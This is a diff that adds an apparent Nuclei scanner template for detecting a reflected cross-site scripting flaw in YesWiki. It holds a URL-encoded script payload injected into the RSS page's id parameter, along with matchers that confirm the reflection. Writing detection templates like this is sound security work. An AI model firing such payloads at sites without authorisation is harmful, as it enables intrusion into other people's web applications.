@@ -1,0 +1,29 @@
+id: yeswiki-xss
+info:
+  name: YesWiki <2022-07-07 - Cross-Site Scripting
+  severity: medium
+  tags:
+  - yeswiki
+  - huntr
+  - xss
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/?PagePrincipale/rss&id=1%27%3Cscript%3Ealert(document.domain)%3C/script%3E'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <script>alert(document.domain)</script>
+    - 'Query failed:'
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
